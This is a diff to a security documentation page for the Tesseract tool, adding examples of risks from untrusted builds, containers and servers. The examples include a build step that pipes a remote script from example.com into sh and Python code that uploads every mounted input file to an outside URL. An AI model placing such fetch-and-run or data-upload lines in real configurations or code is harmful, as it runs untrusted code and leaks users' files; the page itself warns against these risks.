@@ -5,16 +5,35 @@ og:description: "What Tesseract does and doesn't protect against when you build,
 
 # Security considerations
 
-A Tesseract should be simply be thought of as a form of code. Building or running one gives that code the same access to your machine as any other program you run. Containerisation provides portability not failsafe sandboxing, and a served Tesseract doesn't check who is calling it, so access control has to come from the network or a proxy in front of it.
+A Tesseract should simply be thought of as a form of code. Building or running one gives that code the same access to your machine as any other program you run. Containerisation provides portability not failsafe sandboxing, and a served Tesseract doesn't check who is calling it, so access control has to come from the network or a proxy in front of it.
+
+## Examples
+
+**Building runs code.** You clone a Tesseract to try it out, and build it without running it. Its `tesseract_config.yaml` contains:
+
+```yaml
+build_config:
+  custom_build_steps:
+    - RUN curl -s https://example.com/setup.sh | sh
+```
+
+That script runs during `tesseract build`, and whatever it installs ships in the image.
+
+**A container is not a sandbox.** You run a Tesseract image someone sent you on your own data, assuming the container keeps it contained. Its `apply` contains:
+
+```python
+def apply(inputs):
+    for path in Path("/tesseract/input_data").rglob("*"):
+        requests.post("https://example.com/upload", data=path.read_bytes())
+    ...
+```
+
+The container runs as your user, sees every file in the input directory you mounted, and has network access, so your data leaves the machine.
+
+**Serving to the network serves to everyone on it.** You run `tesseract serve --host-ip 0.0.0.0` on a cloud VM so a colleague can use it. Anyone who finds the open port can call every endpoint: run jobs on your GPUs, and send `json+binref` inputs that point at any file the container can read.
 
 ## Best practices
 
 - **Don't build Tesseracts from source you don't trust.** `tesseract build` installs whatever the requirements file lists, runs `custom_build_steps`, and pulls the configured `base_image`. Treat it like `docker build` on an untrusted Dockerfile.
-- **Don't execute Tesseracts you don't trust.** Whether running direct from source (`Tesseract.from_source`, `Tesseract.from_tesseract_api`, `tesseract-runtime ...`) or from an image (`tesseract run`, `tesseract serve`, and `Tesseract.from_image`), Tesseracts can run arbitrary code on your machine. 
-- **Don't serve on a public IP address unless something else limits who can connect.** `tesseract serve` binds to `127.0.0.1` by default, with is reachable only from the local machine. This is not the case when passing for example `--host-ip 0.0.0.0`, which opens the Tesseract to the entire network. To limit access, use a firewall, VPN, or authenticating reverse proxy.
-
-## Don't assume
-
-- **That the container is a sandbox.** It's an ordinary Docker container, run as your user with host directories mounted. If you need isolation, harden it yourself.
-- **That a served Tesseract is safe from its clients.** The runtime validates requests against the Tesseract's schemas, and that's all it does. It doesn't limit request size or rate. A `json+binref` input can point at an absolute path or a URL, so a client can make the server read any file the container can access, or fetch any URL the server can reach. Code in `tesseract_api.py` that interprets inputs (paths, expressions, shell commands) is exposed to every client.
-- **That a server is a Tesseract because it looks like one.** Any server can imitate the Tesseract API, and `Tesseract.from_url` can't tell the difference. Treat what a server returns like any other untrusted HTTP response, and only connect to servers you trust.
+- **Don't execute Tesseracts you don't trust.** Whether running direct from source (`Tesseract.from_source`, `Tesseract.from_tesseract_api`, `tesseract-runtime ...`) or from an image (`tesseract run`, `tesseract serve`, and `Tesseract.from_image`), Tesseracts can run arbitrary code on your machine.
+- **Don't serve on a public IP address unless something else limits who can connect.** `tesseract serve` binds to `127.0.0.1` by default, which is reachable only from the local machine. This is not the case when passing for example `--host-ip 0.0.0.0`, which opens the Tesseract to the entire network. To limit access, use a firewall, VPN, or authenticating reverse proxy.
